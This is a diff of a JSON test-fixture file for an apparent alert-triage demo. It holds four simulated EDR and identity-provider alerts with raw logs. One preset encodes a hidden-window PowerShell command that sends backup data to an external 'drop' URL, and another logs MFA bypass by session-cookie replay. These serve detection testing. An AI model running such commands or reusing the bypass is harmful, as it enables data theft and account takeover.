@@ -1,5 +1,130 @@
 [
-  {"preset_id":"TEST-PKG-1","preset_name":"场景 A · 常规备份验证记忆生效与自动归档","expected_demo_effect":"元数据与语义召回新写入的运维记忆，目标和运行边界吻合，转入低风险自动归档。","alert":{"id":"ALERT-LIVE-001","timestamp":"2026-12-08T02:05:30+08:00","source":"Endpoint EDR (CrowdStrike)","rule":"EDR_ENCODED_POWERSHELL","severity":"high","user":"svc_backup","host":"JUMP-SERVER-01","srcIp":"10.10.2.10","dstIp":"10.20.8.15","encoded_segment":"YmFja3VwLnBzMSAtVGFyZ2V0IDEwLjIwLjguMTUgLURC"}},
-  {"preset_id":"TEST-PKG-2","preset_name":"场景 B · 同账号境外外传触发越界红线","expected_demo_effect":"同账号的记忆命中，但境外恶意目标 IP 和周三下午均越过记忆边界，升级为高危优先处置。","alert":{"id":"ALERT-LIVE-002","timestamp":"2026-12-09T15:40:12+08:00","source":"Endpoint EDR (CrowdStrike)","rule":"EDR_ENCODED_POWERSHELL","severity":"high","user":"svc_backup","host":"JUMP-SERVER-01","srcIp":"10.10.2.10","dstIp":"45.142.212.99","encoded_segment":"YmFja3VwLnBzMSAtT3V0IDQ1LjE0Mi4yMTIuOTkgLURC"}},
-  {"preset_id":"TEST-PKG-3","preset_name":"场景 C · 新扩容跳板机验证语义迁移","expected_demo_effect":"新主机与记忆元数据不同，但行为和目标相似，召回后因主机范围偏移进入人工核验。","alert":{"id":"ALERT-LIVE-003","timestamp":"2026-12-08T02:08:44+08:00","source":"Endpoint EDR (CrowdStrike)","rule":"EDR_ENCODED_POWERSHELL","severity":"high","user":"svc_backup","host":"JUMP-SERVER-02","srcIp":"10.10.2.11","dstIp":"10.20.8.15","encoded_segment":"YmFja3VwLnBzMSAtVGFyZ2V0IDEwLjIwLjguMTUgLURC"}}
+    {
+        "preset_id":  "TEST-PKG-1",
+        "preset_name":  "场景 A · 周二常规备份（验证记忆精确命中与自动归档）",
+        "expected_demo_effect":  "元数据与语义双路召回运维记忆，UTF-16LE 解码目标为 10.20.8.15 且处于周二 02:00-03:00 窗口，自动归档。",
+        "alert":  {
+                      "id":  "ALERT-LIVE-001",
+                      "timestamp":  "2026-12-08T02:05:30+08:00",
+                      "source":  "Endpoint EDR",
+                      "rule":  "EDR_ENCODED_POWERSHELL",
+                      "severity":  "high",
+                      "host":  "JUMP-SERVER-01",
+                      "user":  "svc_backup",
+                      "srcIp":  "10.10.2.10",
+                      "dstIp":  "10.20.8.15",
+                      "detail":  "EventID=1 | ParentImage=svchost.exe(-s Schedule) | Image=powershell.exe | Cmd=powershell.exe -NoProfile -W Hidden -Enc QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0AVABhAHIAZwBlAHQAIAAxADAALgAyADAALgA4AC4AMQA1ACAALQBNAG8AZABlACAAQwBvAGwAZABEAEIA",
+                      "encoded_segment_utf16le":  "QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0AVABhAHIAZwBlAHQAIAAxADAALgAyADAALgA4AC4AMQA1ACAALQBNAG8AZABlACAAQwBvAGwAZABEAEIA",
+                      "encoded_segment_utf8":  "QzpcT3BzXFNjcmlwdHNcYmFja3VwLnBzMSAtVGFyZ2V0IDEwLjIwLjguMTUgLU1vZGUgQ29sZERC",
+                      "raw_log":  {
+                                      "schema_ref":  "OTRF/Security-Datasets:Sysmon_EventID_1",
+                                      "EventID":  1,
+                                      "Computer":  "JUMP-SERVER-01.corp.local",
+                                      "User":  "CORP\\svc_backup",
+                                      "ParentImage":  "C:\\Windows\\System32\\svchost.exe",
+                                      "ParentCommandLine":  "C:\\Windows\\System32\\svchost.exe -k netsvcs -p -s Schedule",
+                                      "CommandLine":  "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0AVABhAHIAZwBlAHQAIAAxADAALgAyADAALgA4AC4AMQA1ACAALQBNAG8AZABlACAAQwBvAGwAZABEAEIA",
+                                      "NetworkDestinationIp":  "10.20.8.15"
+                                  }
+                  }
+    },
+    {
+        "preset_id":  "TEST-PKG-2",
+        "preset_name":  "场景 B · 同运维账号周三外联境外恶意 IP（触发越界红线升级高危）",
+        "expected_demo_effect":  "元数据召回运维记忆，但解码目标为境外防弹主机 45.142.212.99 且时间为周三下午，推翻良性记忆并升级优先处置。",
+        "alert":  {
+                      "id":  "ALERT-LIVE-002",
+                      "timestamp":  "2026-12-09T15:40:12+08:00",
+                      "source":  "Endpoint EDR",
+                      "rule":  "EDR_ENCODED_POWERSHELL",
+                      "severity":  "high",
+                      "host":  "JUMP-SERVER-01",
+                      "user":  "svc_backup",
+                      "srcIp":  "10.10.2.10",
+                      "dstIp":  "45.142.212.99",
+                      "detail":  "EventID=1 | ParentImage=cmd.exe | Image=powershell.exe | Cmd=powershell.exe -NoProfile -W Hidden -Enc QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0ATwB1AHQAIABoAHQAdABwADoALwAvADQANQAuADEANAAyAC4AMgAxADIALgA5ADkALwBkAHIAbwBwACAALQBGAG8AcgBjAGUA",
+                      "encoded_segment_utf16le":  "QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0ATwB1AHQAIABoAHQAdABwADoALwAvADQANQAuADEANAAyAC4AMgAxADIALgA5ADkALwBkAHIAbwBwACAALQBGAG8AcgBjAGUA",
+                      "encoded_segment_utf8":  "QzpcT3BzXFNjcmlwdHNcYmFja3VwLnBzMSAtT3V0IGh0dHA6Ly80NS4xNDIuMjEyLjk5L2Ryb3AgLUZvcmNl",
+                      "raw_log":  {
+                                      "schema_ref":  "OTRF/Security-Datasets:Sysmon_EventID_1",
+                                      "EventID":  1,
+                                      "Computer":  "JUMP-SERVER-01.corp.local",
+                                      "User":  "CORP\\svc_backup",
+                                      "ParentImage":  "C:\\Windows\\System32\\cmd.exe",
+                                      "CommandLine":  "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0ATwB1AHQAIABoAHQAdABwADoALwAvADQANQAuADEANAAyAC4AMgAxADIALgA5ADkALwBkAHIAbwBwACAALQBGAG8AcgBjAGUA",
+                                      "NetworkDestinationIp":  "45.142.212.99"
+                                  }
+                  }
+    },
+    {
+        "preset_id":  "TEST-PKG-3",
+        "preset_name":  "场景 C · 新扩容跳板机执行相同备份脚本（语义迁移 + 变更单交叉验证）",
+        "expected_demo_effect":  "主机 JUMP-SERVER-02 与记忆元数据不同，但语义召回命中且 CMDB/变更单 CHG-2026-1205 证实刚完成扩容，转待人工确认扩展记忆。",
+        "alert":  {
+                      "id":  "ALERT-LIVE-003",
+                      "timestamp":  "2026-12-08T02:08:44+08:00",
+                      "source":  "Endpoint EDR",
+                      "rule":  "EDR_ENCODED_POWERSHELL",
+                      "severity":  "high",
+                      "host":  "JUMP-SERVER-02",
+                      "user":  "svc_backup",
+                      "srcIp":  "10.10.2.11",
+                      "dstIp":  "10.20.8.15",
+                      "detail":  "EventID=1 | ParentImage=svchost.exe(-s Schedule) | Image=powershell.exe | Cmd=powershell.exe -NoProfile -W Hidden -Enc QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0AVABhAHIAZwBlAHQAIAAxADAALgAyADAALgA4AC4AMQA1ACAALQBNAG8AZABlACAAQwBvAGwAZABEAEIA",
+                      "encoded_segment_utf16le":  "QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0AVABhAHIAZwBlAHQAIAAxADAALgAyADAALgA4AC4AMQA1ACAALQBNAG8AZABlACAAQwBvAGwAZABEAEIA",
+                      "encoded_segment_utf8":  "QzpcT3BzXFNjcmlwdHNcYmFja3VwLnBzMSAtVGFyZ2V0IDEwLjIwLjguMTUgLU1vZGUgQ29sZERC",
+                      "raw_log":  {
+                                      "schema_ref":  "OTRF/Security-Datasets:Sysmon_EventID_1",
+                                      "EventID":  1,
+                                      "Computer":  "JUMP-SERVER-02.corp.local",
+                                      "User":  "CORP\\svc_backup",
+                                      "ParentImage":  "C:\\Windows\\System32\\svchost.exe",
+                                      "ParentCommandLine":  "C:\\Windows\\System32\\svchost.exe -k netsvcs -p -s Schedule",
+                                      "CommandLine":  "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand QwA6AFwATwBwAHMAXABTAGMAcgBpAHAAdABzAFwAYgBhAGMAawB1AHAALgBwAHMAMQAgAC0AVABhAHIAZwBlAHQAIAAxADAALgAyADAALgA4AC4AMQA1ACAALQBNAG8AZABlACAAQwBvAGwAZABEAEIA",
+                                      "NetworkDestinationIp":  "10.20.8.15"
+                                  }
+                  }
+    },
+    {
+        "preset_id":  "TEST-PKG-4",
+        "preset_name":  "场景 D · 跨规则泛化验证：非合规境外 IP 异地登录且 MFA 异常（推翻 VPN 记忆）",
+        "expected_demo_effect":  "匹配 MEM-2026-001 (IAM_IMPOSSIBLE_TRAVEL)，但来源 IP 45.142.212.99 非企业 VPN 且会话 Cookie 复用未触发 MFA，越界升级高危。",
+        "alert":  {
+                      "id":  "ALERT-LIVE-004",
+                      "timestamp":  "2026-12-08T11:22:09+08:00",
+                      "source":  "Identity Provider",
+                      "rule":  "IAM_IMPOSSIBLE_TRAVEL",
+                      "severity":  "high",
+                      "host":  "UNMANAGED-DEVICE",
+                      "user":  "li.dev",
+                      "srcIp":  "45.142.212.99",
+                      "dstIp":  "—",
+                      "detail":  "eventType=user.session.start | prev_geo=CN-Shanghai -\u003e curr_geo=RU-Moscow | delta=14m | mfa=BYPASSED_SESSION_REPLAY | device_managed=false",
+                      "raw_log":  {
+                                      "schema_ref":  "Okta_System_Log_API_v1 \u0026 SigmaHQ/sigma:okta_impossible_travel",
+                                      "published":  "2026-12-08T03:22:09.501Z",
+                                      "eventType":  "user.session.start",
+                                      "severity":  "ERROR",
+                                      "actor":  {
+                                                    "alternateId":  "li.dev@corp.com",
+                                                    "displayName":  "Li Ming"
+                                                },
+                                      "client":  {
+                                                     "ipAddress":  "45.142.212.99",
+                                                     "geographicalContext":  {
+                                                                                 "city":  "Moscow",
+                                                                                 "country":  "Russia"
+                                                                             },
+                                                     "device":  "UNMANAGED-DEVICE"
+                                                 },
+                                      "authenticationContext":  {
+                                                                    "credentialType":  "SESSION_COOKIE_REPLAY",
+                                                                    "mfaPassed":  false
+                                                                },
+                                      "outcome":  {
+                                                      "result":  "SUCCESS"
+                                                  }
+                                  }
+                  }
+    }
 ]
